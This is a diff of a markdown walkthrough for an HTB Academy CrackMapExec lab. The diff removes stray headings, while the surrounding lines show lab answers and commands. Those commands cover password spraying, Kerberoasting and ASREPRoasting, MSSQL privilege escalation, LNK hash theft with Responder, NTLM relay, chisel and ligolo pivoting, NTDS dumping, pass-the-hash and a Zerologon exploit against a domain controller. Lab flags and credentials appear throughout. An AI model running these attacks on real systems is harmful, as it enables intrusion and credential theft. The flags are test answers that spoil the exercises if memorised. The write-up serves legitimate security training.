@@ -68,9 +68,6 @@ Method: from section's guide:
 *_Figure 1.1 — Lab execution and output verification (Page 1)_*
 
 
-
-### to list the smb modules
-
 > **Lab Question (Page 2)**: What's the full name of the smb module that starts with zero?
 >
 > **Flag / Answer**: `zerologon`
@@ -94,7 +91,6 @@ to list the smb modules:
 *_Figure 2.2 — Lab execution and output verification (Page 2)_*
 
 
-
 ### Basic SMB Reconnaissance
 
 > **Lab Question (Page 3)**: What's the name of the target machine?
@@ -108,7 +104,6 @@ we run the command:
 ```bash
 crackmapexec smb <target-IP>
 ```
-
 
 
 Question: What's the domain name of the target machine?
@@ -145,7 +140,6 @@ from the same command and screenshot from the previous question:
 *_Figure 4.1 — Lab execution and output verification (Page 4)_*
 
 
-
 ### Exploiting NULL/Anonymous Sessions
 
 > **Lab Question (Page 5)**: What's the account name that start with car?
@@ -173,7 +167,6 @@ crackmapexec smb <target-IP> -u '' -p '' --users | grep
 ```
 
 
-
 Question: Including days, hours and minutes, what is the maximum password
 age?
 Answer: 41 days 23 hours 53 minutes
@@ -191,9 +184,6 @@ crackmapexec smb <target-IP> -u '' -p '' --pass-pol
 ![Figure 5.3 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/using-crackmapexec/p005_03.jpg)
 *_Figure 5.3 — Lab execution and output verification (Page 5)_*
 
-
-
-### to obtain the full list)
 
 > **Lab Question (Page 6)**: Which shared folder do we have READ and WRITE privileges?
 >
@@ -240,7 +230,6 @@ We have READ and WRITE permissions to the share 'linux01'
 *_Figure 7.1 — Lab execution and output verification (Page 7)_*
 
 
-
 ### Password Spraying
 
 > **Lab Question (Page 8)**: What's the password for the user nicole?
@@ -277,9 +266,6 @@ I called the script 'inlane_maker.sh':
 *_Figure 8.1 — Lab execution and output verification (Page 8)_*
 
 
-
-### Lets grant it execution permission, and run
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -298,9 +284,6 @@ The password is 'Inlanefreight02!'.
 ![Figure 9.3 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/using-crackmapexec/p009_03.jpg)
 *_Figure 9.3 — Lab execution and output verification (Page 9)_*
 
-
-
-### For that we will use the command
 
 > **Lab Question (Page 10)**: Which other account has the STATUS_PASSWORD_MUST_CHANGE flag?
 >
@@ -333,9 +316,6 @@ Inlanefreight02! --continue-on-success | grep
 ![Figure 10.2 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/using-crackmapexec/p010_02.jpg)
 *_Figure 10.2 — Lab execution and output verification (Page 10)_*
 
-
-
-### to display only sucsesses
 
 > **Lab Question (Page 11)**: Which user other than peter can also connect via WinRM?
 >
@@ -384,7 +364,6 @@ her out), and 'nicole'.
 *_Figure 11.2 — Lab execution and output verification (Page 11)_*
 
 
-
 ### Finding ASREPRoastable Accounts
 
 > **Lab Question (Page 12)**: Which other account is vulnerable to ASREPRoast?
@@ -429,7 +408,6 @@ proceed from there. *
 
 ![Figure 13.2 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/using-crackmapexec/p013_02.jpg)
 *_Figure 13.2 — Lab execution and output verification (Page 13)_*
-
 
 
 ### Searching for Accounts in Group Policy Objects
@@ -486,7 +464,6 @@ The '[+]' means a successful login.
 *_Figure 15.1 — Lab execution and output verification (Page 15)_*
 
 
-
 ### Working with Modules
 
 > **Lab Question (Page 16)**: What is the secret word displayed in the default search of user descriptions?
@@ -502,7 +479,6 @@ descriptions:
 crackmapexec ldap <target-IP> -d dc01.inlanefreight.htb -u
 grace -p Inlanefreight01! -M user-desc
 ```
-
 
 
 Question: Use the module user-desc with the keyword IP . What's the IP
@@ -521,7 +497,6 @@ cat /home/htb-ac-1099135/.nxc/logs/UserDesc-10.129.124.59-20240930_020905.log | 
 
 ![Figure 16.2 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/using-crackmapexec/p016_02.jpg)
 *_Figure 16.2 — Lab execution and output verification (Page 16)_*
-
 
 
 ### MSSQL Enumeration and Attacks
@@ -565,9 +540,6 @@ included.
 *_Figure 17.2 — Lab execution and output verification (Page 17)_*
 
 
-
-### Lets proceed with retrieving the tables in that database
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -587,9 +559,6 @@ Inlanefreight1998! -M mssql_priv -o ACTION=privesc
 ![Figure 18.3 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/using-crackmapexec/p018_03.jpg)
 *_Figure 18.3 — Lab execution and output verification (Page 18)_*
 
-
-
-### Now lets once again retrieve the 'core_app' tables
 
 > **Lab Question (Page 19)**: What's the content of the file located at "C:\SQL2019\sql_flag.txt"?
 >
@@ -619,14 +588,10 @@ the flag, using the 'type' command (as the shell is cmd-based):
 *_Figure 19.3 — Lab execution and output verification (Page 19)_*
 
 
-
-### the rollback option
-
 ```bash
 crackmapexec mssql <target-IP> -u engels -p
 Inlanefreight1998! -x "type C:\SQL2019\sql_flag.txt"
 ```
-
 
 
 *we can always finish pillaging with rolling back the privilege escalation with
@@ -635,7 +600,6 @@ the rollback option:
 crackmapexec mssql <target-IP> -u engels -p
 Inlanefreight1998! -M mssql_priv -o ACTION=rollback
 ```
-
 
 
 Now we once again wont be able to obtain neither flag:
@@ -650,7 +614,6 @@ Now we once again wont be able to obtain neither flag:
 
 ![Figure 20.3 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/using-crackmapexec/p020_03.jpg)
 *_Figure 20.3 — Lab execution and output verification (Page 20)_*
-
 
 
 ### Finding Kerberoastable Accounts
@@ -670,7 +633,6 @@ sudo nano /etc/hosts
 ```
 and there we put:
 `<target-IP>` dc01.inlanefreight.htb inlanefreight.htb
-
 
 
 Once the domain and IP are linked, we will run the crackmapexec command:
@@ -694,9 +656,6 @@ crackmapexec ldap dc01.inlanefreight.htb -u grace -p
 ![Figure 21.3 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/using-crackmapexec/p021_03.jpg)
 *_Figure 21.3 — Lab execution and output verification (Page 21)_*
 
-
-
-### for krbtgt hash
 
 > **Lab Question (Page 22)**: What's the password for that account?
 >
@@ -741,9 +700,6 @@ hashcat -m 13100 hash.txt rockyou.txt
 *_Figure 22.3 — Lab execution and output verification (Page 22)_*
 
 
-
-### what smb shares the user has READ and WRITE access
-
 > **Lab Question (Page 23)**: Which shared folder does this account have READ and WRITE access to?
 >
 > **Flag / Answer**: `linux01`
@@ -762,7 +718,6 @@ crackmapexec smb <target-IP> -u elieser -p Passw0rd --shares
 
 ![Figure 23.2 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/using-crackmapexec/p023_02.jpg)
 *_Figure 23.2 — Lab execution and output verification (Page 23)_*
-
 
 
 ### Spidering and Finding Juicy Information in an SMB Share
@@ -806,9 +761,6 @@ The file shown here but not on the section's guide example – is 'PCNames.txt'
 *_Figure 24.3 — Lab execution and output verification (Page 24)_*
 
 
-
-### default ones)
-
 > **Lab Question (Page 25)**: Use grace credentials to spider in the shared folder Users with the pattern txt. What's the name of the file you found?
 >
 > **Flag / Answer**: `creds.txt`
@@ -822,7 +774,6 @@ So lets simply change the share to 'Users' in the spider-query:
 crackmapexec smb <target-IP> -u grace -p Inlanefreight01! --
 spider Users --pattern txt
 ```
-
 
 
 Question: Use the spider_plus module to search all shares. In which shared
@@ -845,9 +796,6 @@ crackmapexec smb <target-IP> -u grace -p 'Inlanefreight01!'
 ![Figure 25.2 — Lab execution and output verification (Page 25)](/assets/images/posts/htb-academy/using-crackmapexec/p025_02.jpg)
 *_Figure 25.2 — Lab execution and output verification (Page 25)_*
 
-
-
-### filtering for 'powershelltest.ps1'
 
 > **Lab Question (Page 26)**: What is the password you found in the powershelltest.ps1 file?
 >
@@ -883,7 +831,6 @@ cat powershelltest.ps1
 
 ![Figure 27.1 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/using-crackmapexec/p027_01.jpg)
 *_Figure 27.1 — Lab execution and output verification (Page 27)_*
-
 
 
 ### Proxychains with CME
@@ -923,9 +870,6 @@ execute it there to establish pivot to 'DC01'.
 *_Figure 28.1 — Lab execution and output verification (Page 28)_*
 
 
-
-### Lets ready the proxy
-
 Lets ready the proxy:
 ```bash
 sudo ip tuntap add user <pwnbox-user> mode tun ligolo;
@@ -955,9 +899,6 @@ unzip agent.zip
 ![Figure 29.3 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/using-crackmapexec/p029_03.jpg)
 *_Figure 29.3 — Lab execution and output verification (Page 29)_*
 
-
-
-### and run
 
 #### Technical Methodology & Exploit Execution:
 
@@ -1000,9 +941,6 @@ ping 172.16.1.10 -c 1
 *_Figure 30.3 — Lab execution and output verification (Page 30)_*
 
 
-
-### Lets see what shares we are in
-
 We have a connection!
 
 Lets see what shares we are in:
@@ -1030,9 +968,6 @@ spider flag --pattern txt
 *_Figure 31.3 — Lab execution and output verification (Page 31)_*
 
 
-
-### installed on the pwnbox
-
 There is a 'flag.txt' in that share. Lets download it and read it:
 ```bash
 crackmapexec smb 172.16.1.10 -u grace -p Inlanefreight01! --
@@ -1042,7 +977,6 @@ share flag --get-file flag.txt flag.txt
 ```bash
 cat flag.txt
 ```
-
 
 
 Method 2: proxychains + chisel.
@@ -1067,9 +1001,6 @@ client. We will use chisel version 1.7.7.
 ![Figure 32.2 — Lab execution and output verification (Page 32)](/assets/images/posts/htb-academy/using-crackmapexec/p032_02.jpg)
 *_Figure 32.2 — Lab execution and output verification (Page 32)_*
 
-
-
-### Lets set the chisel server on our attacking pwnbox
 
 Lets set the chisel server on our attacking pwnbox:
 wget
@@ -1110,9 +1041,6 @@ R:socks";
 *_Figure 33.1 — Lab execution and output verification (Page 33)_*
 
 
-
-### And on the server terminal
-
 *
 *
 
@@ -1143,7 +1071,6 @@ cat flag.txt;
 
 ![Figure 34.4 — Lab execution and output verification (Page 34)](/assets/images/posts/htb-academy/using-crackmapexec/p034_04.jpg)
 *_Figure 34.4 — Lab execution and output verification (Page 34)_*
-
 
 
 ### Stealing Hashes
@@ -1181,9 +1108,6 @@ crackmapexec smb -M slinky --options
 *_Figure 35.2 — Lab execution and output verification (Page 35)_*
 
 
-
-### pivoting – to 'DC01'
-
 Now lets run the files, we will be using the 'SERVER' and 'NAME' options:
 ```bash
 crackmapexec smb 172.16.1.10 -u grace -p Inlanefreight01! -M
@@ -1220,9 +1144,6 @@ pivoting – to 'DC01':
 *_Figure 36.4 — Lab execution and output verification (Page 36)_*
 
 
-
-### be intercepted
-
 After several moments – the LNK file in 'DC01' will be triggered, and a hash will
 be intercepted:
 
@@ -1249,9 +1170,6 @@ Julio's password is 'Password1'
 ![Figure 37.3 — Lab execution and output verification (Page 37)](/assets/images/posts/htb-academy/using-crackmapexec/p037_03.jpg)
 *_Figure 37.3 — Lab execution and output verification (Page 37)_*
 
-
-
-### 'CLEANUP'. We will yse the command
 
 > **Lab Question (Page 38)**: Clean the LNK file. Enter DONE when finished.
 >
@@ -1292,9 +1210,6 @@ crackmapexec smb -M drop-sc --options
 *_Figure 38.3 — Lab execution and output verification (Page 38)_*
 
 
-
-### Lets use its options to use the module
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -1319,9 +1234,6 @@ sudo ntlmrelayx.py -tf relay.txt -smb2support --no-http
 ![Figure 39.3 — Lab execution and output verification (Page 39)](/assets/images/posts/htb-academy/using-crackmapexec/p039_03.jpg)
 *_Figure 39.3 — Lab execution and output verification (Page 39)_*
 
-
-
-### We are in! lets take the flag
 
 *
 *
@@ -1353,7 +1265,6 @@ cat c:\relay\flag.txt
 *_Figure 40.4 — Lab execution and output verification (Page 40)_*
 
 
-
 ### Mapping and Enumeration with SMB
 
 > **Lab Question (Page 41)**: Which service account other than julio and svc_workstations appears as logged-on in the target machine?
@@ -1371,7 +1282,6 @@ or 2 to initialize, so we will wait 2 minutes, and run the command:
 crackmapexec smb <target-IP> -u robert -p Inlanefreight01! -
 -loggedon-users
 ```
-
 
 
 Question: Enumerate all computers and identify the one missing in the section
@@ -1429,7 +1339,6 @@ crackmapexec smb <target-IP> -u robert -p Inlanefreight01! -
 *_Figure 42.2 — Lab execution and output verification (Page 42)_*
 
 
-
 ### LDAP and RDP Enumeration
 
 > **Lab Question (Page 43)**: Which account other than the Guest account does not require a password?
@@ -1447,7 +1356,6 @@ crackmapexec ldap <target-IP> -u robert -p Inlanefreight01!
 ```
 
 
-
 Question: To which shared resource does the account that does not have a
 password have Write and Read access?
 Answer: linux01
@@ -1463,9 +1371,6 @@ crackmapexec smb <target-IP> -u 'jorge' -p '' --shares
 *_Figure 43.2 — Lab execution and output verification (Page 43)_*
 
 
-
-### First lets see to what shares 'svc_gmsa$' can access
-
 > **Lab Question (Page 44)**: Identify to which GMSA account jorge has access to read the password.
 >
 > **Flag / Answer**: `svc_gmsa$`
@@ -1477,7 +1382,6 @@ we will use the command:
 ```bash
 crackmapexec ldap <target-IP> -u 'jorge' -p '' --gmsa
 ```
-
 
 
 Question: Use the service account you found to access the shared folder
@@ -1499,9 +1403,6 @@ crackmapexec smb <target-IP> -u svc_gmsa$ -H
 ![Figure 44.2 — Lab execution and output verification (Page 44)](/assets/images/posts/htb-academy/using-crackmapexec/p044_02.jpg)
 *_Figure 44.2 — Lab execution and output verification (Page 44)_*
 
-
-
-### Lets see where is the flag in there
 
 'svc_gmsa$' has the READ permissions of 'serviceaccount' share.
 
@@ -1531,9 +1432,6 @@ cat flag.txt
 *_Figure 45.2 — Lab execution and output verification (Page 45)_*
 
 
-
-### 'Julio:Password1' credentials
-
 > **Lab Question (Page 46)**: Use --screenshot to take a picture using Julio / Password1 creds, then submit DONE as the answer when finished.
 >
 > **Flag / Answer**: `DONE`
@@ -1549,7 +1447,6 @@ screenshot
 ```
 
 
-
 We are given the screenshot path, lets open it with the browser:
 
 ![Figure 46.1 — Lab execution and output verification (Page 46)](/assets/images/posts/htb-academy/using-crackmapexec/p046_01.jpg)
@@ -1558,9 +1455,6 @@ We are given the screenshot path, lets open it with the browser:
 ![Figure 46.2 — Lab execution and output verification (Page 46)](/assets/images/posts/htb-academy/using-crackmapexec/p046_02.jpg)
 *_Figure 46.2 — Lab execution and output verification (Page 46)_*
 
-
-
-### 'Password99!' lets try to execute 'whoami' first
 
 > **Lab Question (Page 47)**: Use reg to change the LocalAccountTokenFilterPolicy to 1 and try to execute commands as localadmin:Password99!. Submit the flag located on the localadmin desktop.
 >
@@ -1602,9 +1496,6 @@ EM /V LocalAccountTokenFilterPolicy /t REG_DWORD /d 1 /f"
 ![Figure 47.3 — Lab execution and output verification (Page 47)](/assets/images/posts/htb-academy/using-crackmapexec/p047_03.jpg)
 *_Figure 47.3 — Lab execution and output verification (Page 47)_*
 
-
-
-### Lets try to re-execute the 'whoami' with the 'localadmin'
 
 > **Lab Question (Page 48)**: Use proxychains to connect to the DC IP 172.16.1.10 and try to login with robert's credentials via SMB. Does robert have privileges to execute commands via SMB? (True or False)
 >
@@ -1666,9 +1557,6 @@ C:\Users\robert\Desktop\flag.txt'
 *_Figure 49.3 — Lab execution and output verification (Page 49)_*
 
 
-
-### directory
-
 > **Lab Question (Page 50)**: Copy the file named julio_keys from the target Administrator's desktop and authenticate using the file with SSH. Submit the flag in Julio's desktop.
 >
 > **Flag / Answer**: `K3y_F1l3s_EveryWh3r3`
@@ -1705,9 +1593,6 @@ sudo service smbd restart
 *_Figure 50.1 — Lab execution and output verification (Page 50)_*
 
 
-
-### now we can make the download
-
 before we make the file transfer – lets give full permissions of the pwnbox
 user's home directory (which is generally not recommended but still..):
 ```bash
@@ -1728,7 +1613,6 @@ ls julio_keys
 ```
 
 
-
 Now all we have left is to use the keys to ssh connect to julio user and obtain
 the flag:
 ```bash
@@ -1741,7 +1625,6 @@ crackmapexec ssh <target-IP> -u julio --key-file julio_keys
 
 ![Figure 51.2 — Lab execution and output verification (Page 51)](/assets/images/posts/htb-academy/using-crackmapexec/p051_02.jpg)
 *_Figure 51.2 — Lab execution and output verification (Page 51)_*
-
 
 
 ### Finding Secrets and Using Them
@@ -1785,9 +1668,6 @@ crackmapexec smb 172.16.1.10 -u robert -p 'Inlanefreight01!'
 *_Figure 52.3 — Lab execution and output verification (Page 52)_*
 
 
-
-### the command we remove the '-v' flag
-
 > **Lab Question (Page 53)**: What's the hash of the account named soti?
 >
 > **Flag / Answer**: `1bc3af33d22c1c2baec10a32db22c72d`
@@ -1814,9 +1694,6 @@ the hashes as well:
 *_Figure 53.3 — Lab execution and output verification (Page 53)_*
 
 
-
-### to get only the hash
-
 > **Lab Question (Page 54)**: Use soti's hash to authenticate to 172.16.1.10 and get the flag from soti's desktop.
 >
 > **Flag / Answer**: `P4%$_tH3_hash_with_S0t1`
@@ -1832,8 +1709,6 @@ C:\Users\soti\Desktop\flag.txt'
 ```
 
 
-
-
 ```bash
 sudo proxychains -q crackmapexec smb 172.16.15.3 -u '' -p ''
 --rid-brute | tail -n +4 | awk '{print $6}' | cut -d '\' -f2
@@ -1845,7 +1720,6 @@ sudo proxychains -q crackmapexec smb 172.16.15.3 -u '' -p ''
 
 ![Figure 54.2 — Lab execution and output verification (Page 54)](/assets/images/posts/htb-academy/using-crackmapexec/p054_02.jpg)
 *_Figure 54.2 — Lab execution and output verification (Page 54)_*
-
 
 
 ### Getting Sessions in a C2 Framework
@@ -1866,7 +1740,6 @@ Question - Optional: Repeat the examples in the section, and mark DONE
 when finished.
 Answer: DONE
 Method: **SKIPPED**
-
 
 
 ### Popular Modules
@@ -1939,15 +1812,11 @@ path. *
 *_Figure 57.2 — Lab execution and output verification (Page 57)_*
 
 
-
-### Now we restart the keepass process
-
 Now we restart the keepass process:
 ```bash
 crackmapexec smb <target-IP> -u julio -p Password1 -M
 ```
 keepass_trigger -o ACTION=RESTART
-
 
 
 Next, we poll the database to the pwnbox:
@@ -1974,7 +1843,6 @@ and the line below it.
 
 ![Figure 58.3 — Lab execution and output verification (Page 58)](/assets/images/posts/htb-academy/using-crackmapexec/p058_03.jpg)
 *_Figure 58.3 — Lab execution and output verification (Page 58)_*
-
 
 
 ### Vulnerability Scan Modules
@@ -2006,9 +1874,6 @@ C:\Users\Administrator\Desktop\flag.txt'
 ![Figure 59.2 — Lab execution and output verification (Page 59)](/assets/images/posts/htb-academy/using-crackmapexec/p059_02.jpg)
 *_Figure 59.2 — Lab execution and output verification (Page 59)_*
 
-
-
-### We will download the exploit and run it
 
 > **Lab Question (Page 60)**: Attempt to exploit one of the vulnerabilities and get the flag located on the Domain Controller Administrator's desktop.
 >
@@ -2048,9 +1913,6 @@ python3 cve-2020-1472-exploit.py dc01 172.16.10.3;
 *_Figure 60.2 — Lab execution and output verification (Page 60)_*
 
 
-
-### or WinRM pass the hash
-
 ```bash
 Exploit complete. Now we can extract the NTDS.dit content of DC01:
 crackmapexec smb 172.16.10.3 -u 'DC01$' -p '' --ntds
@@ -2081,7 +1943,6 @@ others. Some of them were already used in prior modules. *
 
 ![Figure 61.2 — Lab execution and output verification (Page 61)](/assets/images/posts/htb-academy/using-crackmapexec/p061_02.jpg)
 *_Figure 61.2 — Lab execution and output verification (Page 61)_*
-
 
 
 ### Creating Our Own CME Module
@@ -2121,11 +1982,7 @@ sudo nano /etc/hosts
 and in it
 
 
-
-### shares he has access to
-
 `<target-IP>` dc01.inlanefreight.htb inlanefreight.htb
-
 
 
 Once that the IP and domain are linked – lets proceed with the Kerberos
@@ -2135,7 +1992,6 @@ shares he has access to:
 crackmapexec smb <target-IP> -u robert -p Inlanefreight01! -
 -kerberos --shares
 ```
-
 
 
 Lets proceed to create and store Robert TGT (ticket granting ticket) to
@@ -2159,9 +2015,6 @@ Now lets authenticate to 'ldap', 'mssql' and 'smb' using the cached TGT:
 ![Figure 63.3 — Lab execution and output verification (Page 63)](/assets/images/posts/htb-academy/using-crackmapexec/p063_03.png)
 *_Figure 63.3 — Lab execution and output verification (Page 63)_*
 
-
-
-### ldap
 
 ldap:
 ```bash
@@ -2194,7 +2047,6 @@ crackmapexec smb <target-IP> --use-kcache --shares
 *_Figure 64.3 — Lab execution and output verification (Page 64)_*
 
 
-
 ### Mastering the CMEDB
 
 > **Lab Question (Page 65)**: Repeat the examples in the section, and mark DONE when finished.
@@ -2205,7 +2057,6 @@ crackmapexec smb <target-IP> --use-kcache --shares
 #### Technical Methodology & Exploit Execution:
 
 **SKIPPED**
-
 
 
 ### Capstone: Skills Assessment
@@ -2251,18 +2102,12 @@ chmod +x chisel;
 *_Figure 66.1 — Lab execution and output verification (Page 66)_*
 
 
-
-### machine
-
 ![Figure 67.1 — Lab execution and output verification (Page 67)](/assets/images/posts/htb-academy/using-crackmapexec/p067_01.jpg)
 *_Figure 67.1 — Lab execution and output verification (Page 67)_*
 
 ![Figure 67.2 — Lab execution and output verification (Page 67)](/assets/images/posts/htb-academy/using-crackmapexec/p067_02.jpg)
 *_Figure 67.2 — Lab execution and output verification (Page 67)_*
 
-
-
-### didn't made exact count). Lets keep those users in a file
 
 #### Technical Methodology & Exploit Execution:
 
@@ -2290,9 +2135,6 @@ didn't made exact count). Lets keep those users in a file:
 *_Figure 68.3 — Lab execution and output verification (Page 68)_*
 
 
-
-### the hashed using the command
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -2317,9 +2159,6 @@ hashcat -m 18200 asreproast.out rockyou.txt
 ![Figure 69.2 — Lab execution and output verification (Page 69)](/assets/images/posts/htb-academy/using-crackmapexec/p069_02.jpg)
 *_Figure 69.2 — Lab execution and output verification (Page 69)_*
 
-
-
-### 172.16.15.3
 
 > **Lab Question (Page 70)**: Gain access to the SQL01 and submit the contents of the flag located in C:\Users\Public\flag.txt.
 >
@@ -2347,9 +2186,6 @@ and in it:
 ![Figure 70.2 — Lab execution and output verification (Page 70)](/assets/images/posts/htb-academy/using-crackmapexec/p070_02.jpg)
 *_Figure 70.2 — Lab execution and output verification (Page 70)_*
 
-
-
-### Now lets proceed with the kerberoatable accounts discovery
 
 172.16.15.3 dc01.inlanefreight.local inlanefreight.local
 
@@ -2384,9 +2220,6 @@ hashcat -m 13100 kerberoasting.out rockyou.txt
 *_Figure 71.3 — Lab execution and output verification (Page 71)_*
 
 
-
-### Lets proceed in doing a share listing with 'Atul'
-
 The password is 'hooters1' – meaning the credentials are 'Atul:hooters1'.
 
 Lets proceed in doing a share listing with 'Atul':
@@ -2403,7 +2236,6 @@ Lets take a look in it – searching for txt files:
 sudo proxychains -q crackmapexec smb 172.16.15.3 -u Atul -p
 hooters1 --spider DEV --pattern txt
 ```
-
 
 
 We take immediate notice in 'sql_dev_creds.txt' – lets download the file to our
@@ -2462,9 +2294,6 @@ sudo proxychains -q crackmapexec mssql 172.16.15.15 -u
 *_Figure 73.2 — Lab execution and output verification (Page 73)_*
 
 
-
-### enumerating the databases in that host
-
 > **Lab Question (Page 74)**: Gain access to the DEV01 and submit the contents of the flag located in C:\Users\Administrator\Desktop\flag.txt.
 >
 > **Flag / Answer**: `W3_F1nD_Cr3d$_EverY_Wh3re`
@@ -2506,9 +2335,6 @@ sudo proxychains -q crackmapexec mssql 172.16.15.15 -u
 *_Figure 74.3 — Lab execution and output verification (Page 74)_*
 
 
-
-### contains all of those interns
-
 *
 *
 
@@ -2542,9 +2368,6 @@ we call it 'interns.sh':
 ![Figure 75.3 — Lab execution and output verification (Page 75)](/assets/images/posts/htb-academy/using-crackmapexec/p075_03.jpg)
 *_Figure 75.3 — Lab execution and output verification (Page 75)_*
 
-
-
-### Lets give it execution permissions, and run it
 
 Lets give it execution permissions, and run it:
 ```bash
@@ -2589,9 +2412,6 @@ sudo proxychains -q crackmapexec smb 172.16.15.3 -u intern30
 *_Figure 76.4 — Lab execution and output verification (Page 76)_*
 
 
-
-### also have 'note.txt'
-
 'intern30' as writing access to 'DEV_INTERN'.
 We can use the hash stealing technique we used in 'Stealing Hashes' section -
 meaning to plant an 'agent', a special file that upon trigger by a user, it sends
@@ -2621,9 +2441,6 @@ sudo responder -I tun0
 *_Figure 77.3 — Lab execution and output verification (Page 77)_*
 
 
-
-### file
-
 *
 *
 
@@ -2648,9 +2465,6 @@ SHARE=DEV_INTERN FILENAME=secret
 ![Figure 78.4 — Lab execution and output verification (Page 78)](/assets/images/posts/htb-academy/using-crackmapexec/p078_04.jpg)
 *_Figure 78.4 — Lab execution and output verification (Page 78)_*
 
-
-
-### responder
 
 It says a 'searchConnector-ms' file 'secret' was created. Lets check the
 responder:
@@ -2688,9 +2502,6 @@ p 04apple --gmsa
 *_Figure 79.4 — Lab execution and output verification (Page 79)_*
 
 
-
-### see to what shares the user has access to
-
 > **Lab Question (Page 80)**: Read the flag from the shared folder Ccache.
 >
 > **Flag / Answer**: `Non_D0m41n_@dM1ns_H@s_Privs`
@@ -2717,9 +2528,6 @@ see what we can find:
 ![Figure 80.2 — Lab execution and output verification (Page 80)](/assets/images/posts/htb-academy/using-crackmapexec/p080_02.jpg)
 *_Figure 80.2 — Lab execution and output verification (Page 80)_*
 
-
-
-### Lets extract whatever data we can from it
 
 ```bash
 sudo proxychains -q crackmapexec smb 172.16.15.20 -u
@@ -2757,9 +2565,6 @@ eePass/KeePass.config.xml
 *_Figure 81.2 — Lab execution and output verification (Page 81)_*
 
 
-
-### 'password'
-
 →
 ```bash
 sudo proxychains -q crackmapexec smb 172.16.15.20 -u
@@ -2790,9 +2595,6 @@ There is a password 'ASU934as0-dm23asd!', but to whom it belongs?
 ![Figure 82.3 — Lab execution and output verification (Page 82)](/assets/images/posts/htb-academy/using-crackmapexec/p082_03.jpg)
 *_Figure 82.3 — Lab execution and output verification (Page 82)_*
 
-
-
-### Lets spray
 
 We will have to find the user to whom the password belongs with password
 spraying. We will be using the 'userslist.txt' created back in the first question.
@@ -2830,9 +2632,6 @@ sudo proxychains -q crackmapexec smb 172.16.15.3 -u nick -p
 *_Figure 83.2 — Lab execution and output verification (Page 83)_*
 
 
-
-### there
-
 'nick' has READ and WRITE permissions to 'Ccashe' share. Lets look for a flag in
 there:
 ```bash
@@ -2841,14 +2640,12 @@ sudo proxychains -q crackmapexec smb 172.16.15.3 -u nick -p
 ```
 
 
-
 Here is the flag, right in the share. Lets download it:
 ```bash
 sudo proxychains -q crackmapexec smb 172.16.15.3 -u nick -p
 'ASU934as0-dm23asd!' --share Ccache --get-file flag.txt
 ```
 flag.txt
-
 
 
 And read it:
@@ -2862,9 +2659,6 @@ And read it:
 ![Figure 84.3 — Lab execution and output verification (Page 84)](/assets/images/posts/htb-academy/using-crackmapexec/p084_03.jpg)
 *_Figure 84.3 — Lab execution and output verification (Page 84)_*
 
-
-
-### user. maybe there is some Kerberos ticket lying in there
 
 > **Lab Question (Page 85)**: Gain access to the DC01 and submit the contents of the flag located in C:\Users\Administrator\Desktop\flag.txt.
 >
@@ -2907,9 +2701,6 @@ EIGHT.LOCAL@INLANEFREIGHT.LOCAL.ccaches
 *_Figure 85.2 — Lab execution and output verification (Page 85)_*
 
 
-
-### *we can also dump a specific for 'Administrator'
-
 Now we should be able to run operating using 'svc_inlaneadm' with Kerberos
 authentication.
 
@@ -2948,7 +2739,6 @@ sudo proxychains -q crackmapexec smb 172.16.15.3 -u
 Administrator -H '935f8a2f4fc9ec7b45c54a1044c74c08' -x 'type
 C:\Users\Administrator\Desktop\flag.txt'
 ```
-
 
 
 *we can also use '-X' to execute powershell commands as well. Which can also
